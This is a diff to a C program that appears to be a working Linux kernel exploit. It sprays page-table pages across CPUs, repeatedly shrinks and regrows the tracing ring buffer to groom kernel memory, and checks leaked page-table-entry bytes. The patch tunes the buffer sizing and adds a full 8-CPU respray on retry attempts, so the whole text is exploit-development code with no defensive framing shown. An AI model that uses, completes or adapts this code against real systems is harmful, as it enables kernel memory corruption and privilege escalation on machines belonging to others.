@@ -832,7 +832,8 @@ int main(int argc, char **argv) {
            spray_n, spray_b, g_tcpu, g_rcpu);
     if (precheck() != 0) { logmsg("ABORT precheck"); return 2; }
     {
-        long orig_pages = (long)g_orig_buf_kb * 1024 / 4080;
+        long work_kb = g_orig_buf_kb >= 4000 ? g_orig_buf_kb : 16387;
+        long orig_pages = work_kb * 1024 / 4080;
         if (orig_pages < spray_n + 8) {
             logmsg("ABORT: ring too small for spray arithmetic (orig_pages=%ld, spray_n=%d; need >= spray_n+8)",
                    orig_pages, spray_n);
@@ -962,19 +963,39 @@ int main(int argc, char **argv) {
     int target = -1;
     for (int attempt = 0; attempt < 8 && target < 0; attempt++) {
         if (attempt > 0) {
-            /* retry: shrink back to 2 pages and grow again; the attempt-0 PTE
-             * spray stays mapped, only spray_b is repeated on g_tcpu */
-            pin_cpu(g_tcpu);
-            write_plain(TR "/buffer_size_kb", "7");
-            pin_cpu(g_tcpu);
-            char gkb[16]; snprintf(gkb, sizeof(gkb), "%d", grow_kb);
-            write_plain(TR "/buffer_size_kb", gkb);
-            if (spray_b > 0) {
-                uint8_t *sb3 = spray_pte_pages(spray_b, "B");
-                if (sb3) { g_spray_b = sb3; g_spray_b_n = spray_b; gmap_add(sb3, spray_b); }
+            if (grow_kb >= 128) {
+                /* big ring: shrink back to 2 pages and grow again; the attempt-0
+                 * PTE spray stays mapped, only spray_b is repeated on g_tcpu */
+                pin_cpu(g_tcpu);
+                write_plain(TR "/buffer_size_kb", "7");
+                pin_cpu(g_tcpu);
+                char gkb[16]; snprintf(gkb, sizeof(gkb), "%d", grow_kb);
+                write_plain(TR "/buffer_size_kb", gkb);
+                if (spray_b > 0) {
+                    uint8_t *sb3 = spray_pte_pages(spray_b, "B");
+                    if (sb3) { g_spray_b = sb3; g_spray_b_n = spray_b; gmap_add(sb3, spray_b); }
+                }
+                pin_cpu(g_rcpu);
+                logmsg("phase3 retry attempt=%d (shrink+grow+spray_b)", attempt);
+            } else {
+                /* small ring: replicate attempt 0 (shrink, 8-CPU respray, grow, spray_b) */
+                pin_cpu(g_tcpu);
+                write_plain(TR "/buffer_size_kb", "7");
+                pin_cpu(g_tcpu);
+                char gkb[16]; snprintf(gkb, sizeof(gkb), "%d", grow_kb);
+                write_plain(TR "/buffer_size_kb", gkb);
+                if (spray_b > 0) {
+                    uint8_t *sb3 = spray_pte_pages(spray_b, "B");
+                    if (sb3) { g_spray_b = sb3; g_spray_b_n = spray_b; gmap_add(sb3, spray_b); }
+                }
+                for (int c = 0; c < 8; c++) {
+                    pin_cpu(c);
+                    uint8_t *sb2 = spray_pte_pages(spray_n, "R");
+                    if (sb2) gmap_add(sb2, spray_n);
+                }
+                pin_cpu(g_rcpu);
+                logmsg("phase3 retry attempt=%d (full respray)", attempt);
             }
-            pin_cpu(g_rcpu);
-            logmsg("phase3 retry attempt=%d (shrink+grow+spray_b)", attempt);
         }
         nr_pages = (uint64_t)((grow_kb * 1024 + 4079) / 4080);
         logmsg("nr_pages~%llu (grow_kb=%d attempt=%d)", (unsigned long long)nr_pages, grow_kb, attempt);
@@ -999,8 +1020,9 @@ int main(int argc, char **argv) {
         tmark("p3_pg");
         memset(good, 0, sizeof(good));
         {
+            uint32_t lo_exp = (uint32_t)(pte_zero & 0xffffffffULL);
             uint8_t hi_exp = (uint8_t)((pte_zero >> 56) & 0xff);
-            /* 2 slots per page: low 4 bytes of PTE[0] (pte_zero) + top byte at +7 */
+            /* 2 slots per page: 6 low bytes of PTE[0] (pte_zero) + top byte at +7 */
             uint32_t lo6 = (uint32_t)(pte_zero & 0xffffffffULL);
             for (int b0 = 0; b0 < np; b0 += 8) {
                 int cnt = np - b0 > 8 ? 8 : np - b0;
